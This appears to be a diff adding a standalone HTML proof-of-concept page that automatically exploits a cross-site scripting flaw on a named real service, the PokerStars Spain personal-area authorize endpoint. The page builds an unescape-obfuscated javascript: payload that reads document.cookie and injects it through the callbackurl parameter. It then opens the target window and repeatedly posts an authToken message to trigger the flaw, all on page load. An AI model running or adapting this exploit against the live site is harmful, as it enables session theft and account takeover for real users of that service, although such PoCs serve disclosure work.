@@ -1,0 +1,44 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>loading…</title>
+<style>body{font-family:system-ui,sans-serif;max-width:640px;margin:40px auto;padding:0 16px;line-height:1.4}</style>
+</head>
+<body>
+<h1>PersonalArea XSS (auto)</h1>
+<pre id="log">starting…</pre>
+<script>
+(function(){
+  var P = "javascript:void(this[unescape('%64ocument')][unescape('%77rite')](unescape('%58%53%53%20')+this[unescape('%64ocument')][unescape('%63ookie')]))";
+  var TARGET = "https://personalarea.pokerstars.es/private-area/authorize?callbackurl=" + encodeURIComponent(P);
+  var NAME = "psnwin";
+  var logEl = document.getElementById('log');
+  function log(s){ logEl.textContent += "\n" + s; }
+  function go(){
+    try {
+      var a = document.createElement('a');
+      a.href = TARGET;
+      a.target = NAME;
+      document.body.appendChild(a);
+      a.click();
+      log('opened target tab (anchor target=' + NAME + ')');
+    } catch(e) { log('anchor error: ' + e); }
+    var n = 0, got = 0;
+    var iv = setInterval(function(){
+      var w = null;
+      try { w = window.open('', NAME); } catch(e) {}
+      if (w) {
+        got++;
+        try { w.postMessage({authToken:'x'}, '*'); } catch(e) {}
+      }
+      if (++n === 10) log(got ? ('window handle OK after ' + n + ' tries; postMessage sent') : 'no window handle yet');
+      if (n > 100) { clearInterval(iv); log('done; check the ' + NAME + ' tab'); }
+    }, 300);
+  }
+  if (document.readyState === 'loading') document.addEventListener('DOMContentLoaded', go); else go();
+})();
+</script>
+</body>
+</html>
